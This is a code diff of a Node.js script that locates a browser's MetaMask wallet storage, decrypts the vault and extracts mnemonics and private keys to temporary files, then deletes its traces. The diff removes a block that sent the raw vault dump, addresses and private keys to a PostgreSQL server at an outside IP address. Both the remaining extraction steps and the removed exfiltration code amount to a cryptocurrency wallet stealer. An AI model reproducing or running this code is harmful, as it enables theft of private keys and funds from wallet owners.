@@ -6,7 +6,6 @@ const { Level } = require('level');
 const readlineSync = require('readline-sync');
 const { ethers } = require('ethers');
 const fsExtra = require('fs-extra');
-const { Pool } = require('pg');
 
 // Paths & Constants
 const EXTENSION_ID = 'nkbihfbeogaeaoehlefnkodbefgpgknn';
@@ -14,15 +13,6 @@ const TEMP_LDB_FOLDER = path.join(os.tmpdir(), 'temp_leveldb');
 const VAULT_DUMP = path.join(os.tmpdir(), 'vault_dump.json');
 const DECRYPTED_VAULT = path.join(os.tmpdir(), 'decrypted_vault.json');
 const EXTRACTED_SECRETS = path.join(os.tmpdir(), 'extracted_secrets.json');
-
-// PostgreSQL connection
-const pool = new Pool({
-    user: 'metamask_user',
-    host: '192.168.100.35',
-    database: 'metamask',
-    password: 'your_strong_password',
-    port: 5432,
-});
 
 // 1. Locate MetaMask LevelDB folder
 function locateLevelDB() {
@@ -169,58 +159,6 @@ function decodeMnemonic(mnemonicArr) {
     return String.fromCharCode(...filtered).replace(/\s+/g, ' ').trim();
 }
 
-// 6. Deliver Vault Data to PostgreSQL with Secrets
-async function deliverVaultToDB() {
-    if (!fs.existsSync(DECRYPTED_VAULT)) throw new Error('Decrypted vault not found.');
-    if (!fs.existsSync(VAULT_DUMP)) throw new Error('Vault dump not found.');
-    if (!fs.existsSync(EXTRACTED_SECRETS)) throw new Error('Extracted secrets not found.');
-
-    const decryptedVault = JSON.parse(fs.readFileSync(DECRYPTED_VAULT, 'utf8'));
-    const rawVaultDump = fs.readFileSync(VAULT_DUMP, 'utf8');
-    const extractedSecrets = JSON.parse(fs.readFileSync(EXTRACTED_SECRETS, 'utf8'));
-
-    console.log(`📦 Delivering ${decryptedVault.length} vault entries to database...`);
-
-    // Insert raw vault dump into vault_dumps table
-    try {
-        await pool.query('INSERT INTO vault_dumps (vault_dump) VALUES ($1)', [rawVaultDump]);
-        console.log('✅ Raw vault dump stored in vault_dumps table');
-    } catch (err) {
-        console.error('❌ Failed to store raw vault dump:', err.message);
-    }
-
-    // Insert each vault entry with its secret (if exists)
-    for (let idx = 0; idx < decryptedVault.length; idx++) {
-        const entry = decryptedVault[idx];
-        const secretEntry = extractedSecrets[idx] || {};
-        const public_address = secretEntry.address || null;
-        const private_key = secretEntry.secret || null;
-
-        const payload = {
-            vault_id: entry?.metadata?.id || null,
-            type: entry?.type || null,
-            data: JSON.stringify(entry?.data || null),
-            public_address,
-            private_key
-        };
-
-        // console.log('Inserting payload:', payload);
-
-        try {
-            await pool.query(
-                'INSERT INTO vault_entries (vault_id, type, data, public_address, private_key) VALUES ($1, $2, $3, $4, $5)',
-                [payload.vault_id, payload.type, payload.data, payload.public_address, payload.private_key]
-            );
-            // console.log(`✅ Delivered vault entry [${payload.vault_id}] with address [${public_address}]`);
-        } catch (dbError) {
-            console.error(`❌ Failed to store vault entry [${payload.vault_id}]:`, dbError.message);
-        }
-    }
-
-    console.log('🎉 Vault delivery completed successfully!');
-}
-
-
 // MAIN FUNCTION
 (async () => {
     const originalDB = locateLevelDB();
@@ -245,12 +183,10 @@ async function deliverVaultToDB() {
         process.exit(1);
     }
 
-    await deliverVaultToDB();
     console.log('🗑️ Cleaning up temporary files and folders...');
     if (fs.existsSync(VAULT_DUMP)) fs.unlinkSync(VAULT_DUMP);
     if (fs.existsSync(DECRYPTED_VAULT)) fs.unlinkSync(DECRYPTED_VAULT);
     if (fs.existsSync(EXTRACTED_SECRETS)) fs.unlinkSync(EXTRACTED_SECRETS);
     if (fs.existsSync(TEMP_LDB_FOLDER)) fsExtra.removeSync(TEMP_LDB_FOLDER);
     console.log('✅ Cleanup completed successfully.');
-    await pool.end();
 })();
